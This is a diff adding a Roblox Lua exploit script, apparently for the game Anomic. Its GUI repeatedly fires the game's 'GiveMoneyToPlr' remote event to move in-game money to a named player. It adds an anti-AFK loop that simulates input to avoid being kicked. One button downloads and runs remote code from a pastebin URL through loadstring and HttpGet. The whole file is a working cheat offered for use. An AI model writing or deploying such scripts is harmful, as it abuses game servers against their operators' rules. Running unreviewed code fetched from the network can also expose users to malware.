@@ -1,0 +1,245 @@
+local Players = game:GetService('Players')
+local TweenService = game:GetService('TweenService')
+local ReplicatedStorage = game:GetService('ReplicatedStorage')
+local UserInputService = game:GetService('UserInputService')
+local VirtualUser = game:GetService('VirtualUser')
+
+local player = Players.LocalPlayer
+
+getgenv().FREEMONEYLOL = getgenv().FREEMONEYLOL or false
+getgenv().ANTIAFK_ENABLED = getgenv().ANTIAFK_ENABLED or false
+
+-- GUI SETUP
+local gui = Instance.new('ScreenGui')
+gui.Name = 'SendMoneyGui'
+gui.ResetOnSpawn = false
+gui.Parent = player:WaitForChild('PlayerGui')
+
+local frame = Instance.new('Frame')
+frame.Size = UDim2.new(0, 320, 0, 240) -- increased height for extra button
+frame.Position = UDim2.new(0.5, -160, 0.5, -120)
+frame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+frame.BackgroundTransparency = 0.25
+frame.Active = true
+frame.Draggable = true
+frame.Parent = gui
+Instance.new('UICorner', frame).CornerRadius = UDim.new(0, 12)
+
+local title = Instance.new('TextLabel')
+title.Size = UDim2.new(1, 0, 0, 30)
+title.BackgroundTransparency = 1
+title.Text = 'logans moneysending macro'
+title.TextColor3 = Color3.fromRGB(255, 255, 255)
+title.Font = Enum.Font.SourceSansBold
+title.TextSize = 20
+title.Parent = frame
+
+local targetBox = Instance.new('TextBox')
+targetBox.Size = UDim2.new(1, -20, 0, 30)
+targetBox.Position = UDim2.new(0, 10, 0, 40)
+targetBox.PlaceholderText = 'Target player name'
+targetBox.Text = ''
+targetBox.BackgroundColor3 = Color3.fromRGB(20, 20, 20)
+targetBox.TextColor3 = Color3.fromRGB(255, 255, 255)
+targetBox.Font = Enum.Font.SourceSans
+targetBox.TextSize = 16
+targetBox.Parent = frame
+Instance.new('UICorner', targetBox).CornerRadius = UDim.new(0, 8)
+
+local amountBox = Instance.new('TextBox')
+amountBox.Size = UDim2.new(1, -20, 0, 30)
+amountBox.Position = UDim2.new(0, 10, 0, 80)
+amountBox.PlaceholderText = 'Amount 1-250000'
+amountBox.Text = ''
+amountBox.BackgroundColor3 = Color3.fromRGB(20, 20, 20)
+amountBox.TextColor3 = Color3.fromRGB(255, 255, 255)
+amountBox.Font = Enum.Font.SourceSans
+amountBox.TextSize = 16
+amountBox.Parent = frame
+Instance.new('UICorner', amountBox).CornerRadius = UDim.new(0, 8)
+
+-- MONEY SEND TOGGLE
+local toggleBtn = Instance.new('TextButton')
+toggleBtn.Size = UDim2.new(0.48, -5, 0, 30)
+toggleBtn.Position = UDim2.new(0, 10, 0, 120)
+toggleBtn.Text = 'send the money'
+toggleBtn.BackgroundColor3 = Color3.fromRGB(0, 65, 194)
+toggleBtn.TextColor3 = Color3.fromRGB(255, 255, 225)
+toggleBtn.Font = Enum.Font.SourceSansBold
+toggleBtn.TextSize = 16
+toggleBtn.Parent = frame
+Instance.new('UICorner', toggleBtn).CornerRadius = UDim.new(0, 8)
+
+-- CLOSE BUTTON
+local closeBtn = Instance.new('TextButton')
+closeBtn.Size = UDim2.new(0.48, -5, 0, 30)
+closeBtn.Position = UDim2.new(0.52, 0, 0, 120)
+closeBtn.Text = 'bye'
+closeBtn.BackgroundColor3 = Color3.fromRGB(40, 40, 40)
+closeBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+closeBtn.Font = Enum.Font.SourceSansBold
+closeBtn.TextSize = 16
+closeBtn.Parent = frame
+Instance.new('UICorner', closeBtn).CornerRadius = UDim.new(0, 8)
+
+-- ANTI-AFK TOGGLE
+local afkFrame = Instance.new('Frame')
+afkFrame.Size = UDim2.new(1, -20, 0, 30)
+afkFrame.Position = UDim2.new(0, 10, 0, 160)
+afkFrame.BackgroundTransparency = 1
+afkFrame.Parent = frame
+
+local checkBox = Instance.new('Frame')
+checkBox.Size = UDim2.new(0, 24, 0, 24)
+checkBox.Position = UDim2.new(0, 0, 0, 3)
+checkBox.BackgroundColor3 = Color3.fromRGB(30, 30, 30)
+checkBox.Parent = afkFrame
+Instance.new('UICorner', checkBox).CornerRadius = UDim.new(0, 6)
+
+local checkMark = Instance.new('Frame')
+checkMark.Size = UDim2.new(0, 0, 1, 0)
+checkMark.BackgroundColor3 = Color3.fromRGB(139, 0, 0)
+checkMark.Parent = checkBox
+Instance.new('UICorner', checkMark).CornerRadius = UDim.new(0, 6)
+
+local afkLabel = Instance.new('TextLabel')
+afkLabel.Size = UDim2.new(0, 200, 1, 0)
+afkLabel.Position = UDim2.new(0, 35, 0, 0)
+afkLabel.BackgroundTransparency = 1
+afkLabel.Text = 'toggle for antiafk'
+afkLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+afkLabel.Font = Enum.Font.SourceSans
+afkLabel.TextSize = 18
+afkLabel.TextXAlignment = Enum.TextXAlignment.Left
+afkLabel.Parent = afkFrame
+
+local runBtn = Instance.new('TextButton')
+runBtn.Size = UDim2.new(1, -20, 0, 30)
+runBtn.Position = UDim2.new(0, 10, 0, 200)
+runBtn.Text = 'infinite yeild anomic'
+runBtn.BackgroundColor3 = Color3.fromRGB(90, 0, 0)
+runBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+runBtn.Font = Enum.Font.SourceSansBold
+runBtn.TextSize = 16
+runBtn.Parent = frame
+Instance.new('UICorner', runBtn).CornerRadius = UDim.new(0, 8)
+
+-- Button Animation
+local function toggleCheckBox(state)
+    local goalSize = state and UDim2.new(1, 0, 1, 0) or UDim2.new(0, 0, 1, 0)
+    local goalColor = state and Color3.fromRGB(139, 0, 0)
+        or Color3.fromRGB(60, 60, 60)
+    TweenService
+        :Create(
+            checkMark,
+            TweenInfo.new(0.25, Enum.EasingStyle.Quad, Enum.EasingDirection.Out),
+            {
+                Size = goalSize,
+                BackgroundColor3 = goalColor,
+            }
+        )
+        :Play()
+end
+
+-- ANTI AFK LOOP
+task.spawn(function()
+    while task.wait(30) do
+        if getgenv().ANTIAFK_ENABLED then
+            VirtualUser:Button2Down(
+                Vector2.new(0, 0),
+                workspace.CurrentCamera.CFrame
+            )
+            task.wait(1)
+            VirtualUser:Button2Up(
+                Vector2.new(0, 0),
+                workspace.CurrentCamera.CFrame
+            )
+            print('im keeping you active to keep sending')
+        end
+    end
+end)
+
+checkBox.InputBegan:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 then
+        getgenv().ANTIAFK_ENABLED = not getgenv().ANTIAFK_ENABLED
+        toggleCheckBox(getgenv().ANTIAFK_ENABLED)
+        print(
+            getgenv().ANTIAFK_ENABLED and 'hi u wont be kicked now'
+                or 'yea ur getting kicked in 20 mins'
+        )
+    end
+end)
+
+-- UI TOGGLE
+local isOpen = true
+local closedPos = UDim2.new(0.5, -160, 1.5, 0)
+local openPos = frame.Position
+
+local function toggleUI()
+    if isOpen then
+        TweenService:Create(frame, TweenInfo.new(0.3), { Position = closedPos })
+            :Play()
+    else
+        TweenService:Create(frame, TweenInfo.new(0.3), { Position = openPos })
+            :Play()
+    end
+    isOpen = not isOpen
+end
+
+closeBtn.MouseButton1Click:Connect(toggleUI)
+UserInputService.InputBegan:Connect(function(input, processed)
+    if not processed and input.KeyCode == Enum.KeyCode.P then
+        toggleUI()
+    end
+end)
+
+-- MONEY SEND LOOP
+local debounce = false
+toggleBtn.MouseButton1Click:Connect(function()
+    if debounce then
+        return
+    end
+    debounce = true
+
+    getgenv().FREEMONEYLOL = not getgenv().FREEMONEYLOL
+    toggleBtn.Text = getgenv().FREEMONEYLOL and 'stop the moneyflow'
+        or 'send the money'
+    toggleBtn.BackgroundColor3 = getgenv().FREEMONEYLOL
+            and Color3.fromRGB(150, 0, 0)
+        or Color3.fromRGB(0, 65, 194)
+    print(
+        getgenv().FREEMONEYLOL and 'money will begin sending'
+            or 'sending aborted'
+    )
+
+    task.wait(0.3)
+    debounce = false
+end)
+
+task.spawn(function()
+    while true do
+        if getgenv().FREEMONEYLOL then
+            local targetName, amount = targetBox.Text, amountBox.Text
+            if targetName ~= '' and amount ~= '' then
+                local target = Players:FindFirstChild(targetName)
+                if target then
+                    ReplicatedStorage:WaitForChild('_CS.Events')
+                        :WaitForChild('GiveMoneyToPlr')
+                        :FireServer(target, amount)
+                    print('MONEY SENT', target.Name, '→', amount)
+                else
+                    warn('hey bud that guy dont exist', targetName)
+                end
+            else
+                warn('fill both boxes idiot')
+            end
+        end
+        task.wait(12)
+    end
+end)
+
+-- inf yeild
+runBtn.MouseButton1Click:Connect(function()
+    print('Running inf yeild script...')
+    loadstring(game:HttpGet('https://pastebin.com/raw/mrbfvGvn'))()
+end)
